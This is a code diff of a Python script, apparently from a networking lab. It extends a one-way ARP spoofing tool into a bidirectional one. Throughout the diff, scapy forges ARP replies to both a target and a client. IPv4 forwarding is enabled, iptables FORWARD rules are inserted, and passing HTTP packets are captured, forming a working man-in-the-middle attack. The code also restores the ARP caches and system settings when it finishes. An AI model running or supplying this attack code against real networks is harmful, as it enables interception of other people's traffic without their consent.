@@ -1,4 +1,4 @@
-"""Bounded, one-way ARP lab: Target's Client binding only; Linux IPv4 forwarding."""
+"""Bounded two-way ARP lab with per-endpoint restoration and Linux forwarding."""
 from datetime import datetime, timezone
 import fcntl
 import ipaddress
@@ -101,14 +101,18 @@ def discover(scapy, iface, local, own_mac, ip, expected=''):
 
 class Forwarding:
     """Restore only settings this worker changed, including ip_forward side effects."""
-    def __init__(self, iface, target, peer, target_mac, run_id):
+    def __init__(self, iface, target, peer, target_mac, peer_mac, run_id):
         self.iface = iface
         self.saved = {}
         self.touched = False
-        self.rule = ('-i', iface, '-o', iface, '-s', target, '-d', peer,
-                     '-m', 'mac', '--mac-source', target_mac,
-                     '-m', 'comment', '--comment', f'pbl4-s2-{run_id}', '-j', 'ACCEPT')
-        self.rule_attempted = False
+        self.rules = [
+            ('-i', iface, '-o', iface, '-s', source, '-d', destination,
+             '-m', 'mac', '--mac-source', source_mac,
+             '-m', 'comment', '--comment', f'pbl4-s2-{run_id}-{side}', '-j', 'ACCEPT')
+            for side, source, destination, source_mac in (
+                ('target', target, peer, target_mac), ('client', peer, target, peer_mac))
+        ]
+        self.attempted_rules = []
 
     def enable(self):
         paths = [SYSCTL / 'ip_forward']
@@ -130,19 +134,20 @@ class Forwarding:
                 path.write_text(desired + '\n')
         if forward.read_text().strip() != '1':
             raise PrerequisiteError('Could not enable IPv4 forwarding')
-        self.rule_attempted = True
-        command('iptables', '-w', '0', '-I', 'FORWARD', '1', *self.rule)
-        command('iptables', '-w', '0', '-C', 'FORWARD', *self.rule)
+        for rule in self.rules:
+            self.attempted_rules.append(rule)
+            command('iptables', '-w', '0', '-I', 'FORWARD', '1', *rule)
+            command('iptables', '-w', '0', '-C', 'FORWARD', *rule)
 
     def restore(self):
         errors = []
-        if self.rule_attempted:
+        for rule in reversed(self.attempted_rules):
             try:
-                command('iptables', '-w', '0', '-D', 'FORWARD', *self.rule)
+                command('iptables', '-w', '0', '-D', 'FORWARD', *rule)
             except (OSError, subprocess.SubprocessError):
                 # An insert can fail before creating anything. Verify absence before declaring cleanup failed.
                 try:
-                    command('iptables', '-w', '0', '-C', 'FORWARD', *self.rule)
+                    command('iptables', '-w', '0', '-C', 'FORWARD', *rule)
                 except subprocess.CalledProcessError as exc:
                     if exc.returncode != 1:
                         errors.append('forward_rule')
@@ -363,20 +368,28 @@ def run(config, scapy):
     if target_mac == peer_mac:
         raise PrerequisiteError('S2 endpoints have the same MAC; check proxy ARP or hotspot isolation')
     sender = scapy.conf.L2socket(iface=iface)
-    forwarding = Forwarding(iface, target, peer, target_mac, config['run_id'])
+    forwarding = Forwarding(iface, target, peer, target_mac, peer_mac, config['run_id'])
     observer = PacketObserver(scapy, iface, target, peer, target_mac, own_mac) if observe else None
-    forged = scapy.Ether(src=own_mac, dst=target_mac) / scapy.ARP(
-        op=2, hwsrc=own_mac, psrc=peer, hwdst=target_mac, pdst=target)
-    # Use our Ethernet source on Wi-Fi. ARP hwsrc carries the real binding to restore.
-    restored = scapy.Ether(src=own_mac, dst=target_mac) / scapy.ARP(
-        op=2, hwsrc=peer_mac, psrc=peer, hwdst=target_mac, pdst=target)
+    endpoints = (('target', target, target_mac, peer, peer_mac),
+                 ('client', peer, peer_mac, target, target_mac))
+    forged, restored = {}, {}
+    for side, destination, destination_mac, claimed_ip, real_mac in endpoints:
+        forged[side] = scapy.Ether(src=own_mac, dst=destination_mac) / scapy.ARP(
+            op=2, hwsrc=own_mac, psrc=claimed_ip, hwdst=destination_mac, pdst=destination)
+        # Wi-Fi Ethernet source stays ours. ARP hwsrc restores the real binding.
+        restored[side] = scapy.Ether(src=own_mac, dst=destination_mac) / scapy.ARP(
+            op=2, hwsrc=real_mac, psrc=claimed_ip, hwdst=destination_mac, pdst=destination)
     measurements = dict(traffic_mode='RAW_ARP_REPLY', interface=iface, target_ip=target,
                         client_ip=peer, target_mac=target_mac, client_mac=peer_mac, attacker_mac=own_mac,
                         send_calls_succeeded=0, restore_send_calls_succeeded=0,
-                        target_cache_verified=False, forwarding_path_verified=False,
+                        arp_mode='BIDIRECTIONAL',
+                        send_calls_by_endpoint={'target': 0, 'client': 0},
+                        restore_send_calls_by_endpoint={'target': 0, 'client': 0},
+                        target_cache_verified=False, client_cache_verified=False,
+                        forwarding_path_verified=False,
                         captured_packet_total=0, captured_packets_truncated=False,
                         captured_packets=[])
-    attempted = False
+    attempted = set()
     cancelled = False
     errors = []
     failure = None
@@ -392,9 +405,13 @@ def run(config, scapy):
         deadline = started + duration
         while time.monotonic() < deadline:
             check_stop()
-            attempted = True
-            sender.send(forged)
-            measurements['send_calls_succeeded'] += 1
+            for side in forged:
+                check_stop()
+                # A failed send may still have reached the wire. Restore every attempted side.
+                attempted.add(side)
+                sender.send(forged[side])
+                measurements['send_calls_succeeded'] += 1
+                measurements['send_calls_by_endpoint'][side] += 1
             if observe:
                 if observer is not None:
                     batch, total = observer.drain_new()
@@ -409,17 +426,22 @@ def run(config, scapy):
     except Exception as exc:
         failure = exc
     finally:
-        # Keep forwarding available while repairing the Target binding; ignore cancellation during repair.
+        # Repair both bindings before disabling forwarding, even after cancellation or partial failure.
         if attempted:
             for _ in range(6):
-                try:
-                    sender.send(restored)
-                    measurements['restore_send_calls_succeeded'] += 1
-                except Exception:
-                    pass
+                for side in restored:
+                    if side not in attempted:
+                        continue
+                    try:
+                        sender.send(restored[side])
+                        measurements['restore_send_calls_succeeded'] += 1
+                        measurements['restore_send_calls_by_endpoint'][side] += 1
+                    except Exception:
+                        pass
                 time.sleep(0.25)
-            if measurements['restore_send_calls_succeeded'] == 0:
-                errors.append('arp_restore')
+            for side in sorted(attempted):
+                if measurements['restore_send_calls_by_endpoint'][side] == 0:
+                    errors.append(f'arp_restore_{side}')
         if observer is not None:
             observer.stop()
             batch, total = observer.drain_new()
@@ -442,7 +464,7 @@ def run(config, scapy):
     summary = (
         f"ARP send/restore operations finished · captured {measurements['captured_packet_total']} HTTP packet(s)."
         if measurements['captured_packet_total'] > 0
-        else 'ARP send/restore operations finished. Verify Target ARP cache and connectivity independently.'
+        else 'Two-way ARP send/restore finished. Verify both endpoint ARP caches and connectivity independently.'
     )
     return result(summary,
                   measurements, outcome='INCONCLUSIVE' if cancelled or errors or failure else 'OBSERVED',
